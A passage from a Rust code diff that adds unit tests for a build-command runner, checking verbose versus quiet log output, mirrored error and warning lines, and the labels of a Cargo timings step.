+        let mut mirrored = Vec::new();
+        let verbose_err = run_checked_inner(
+            verbose_cmd,
+            "Compiling demo",
+            |_| {},
+            |kept| mirrored.push(kept.to_owned()),
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let verbose_log = fs::read_to_string(log_path()).unwrap();
+
+        assert_eq!(verbose_err.error, quiet_err.error);
+        assert_eq!(verbose_log, quiet_log);
+        assert!(!mirrored.iter().any(|line| line.contains("Building [=>")));
+        assert_eq!(mirrored[0], "warning: unused item");
+        assert_eq!(mirrored[1], "error[E0425]: cannot find value `x`");
+        assert_eq!(
+            mirrored.last().map(String::as_str),
+            Some("note: tail line 13")
+        );
+    }
+
+    #[test]
+    fn timings_step_labels_report_path_or_no_cargo() {
+        let report = PathBuf::from("/tmp/target/cargo-timings/cargo-timing.html");
+        assert_eq!(
+            Step::Timings(Some(report.clone())).label(),
+            format!("Cargo timings: {}", report.display())
+        );
+        assert_eq!(
+            Step::Timings(None).label(),
+            "Cargo timings: no Cargo build ran."
+        );
     }
 }
 
